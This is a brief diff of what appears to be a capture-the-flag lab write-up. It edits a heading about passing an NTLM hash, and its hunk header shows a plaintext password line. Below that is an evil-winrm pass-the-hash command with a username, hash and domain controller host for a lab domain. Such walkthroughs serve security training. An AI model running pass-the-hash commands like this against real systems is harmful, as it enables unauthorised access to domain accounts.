@@ -271,7 +271,7 @@ Password = MYpassword123#
 
 ## Full domain compromised 
 
-## Passing the hash to access to the flag 
+## Passing the hash to access to the flag (make sure to pass the NTLM hash)
 
 ```bash
 evil-winrm -u 'the_emperor' -H 'd87640b0d83dc7f90f5f30bd6789b133' -i dc01.hacksmarter.local
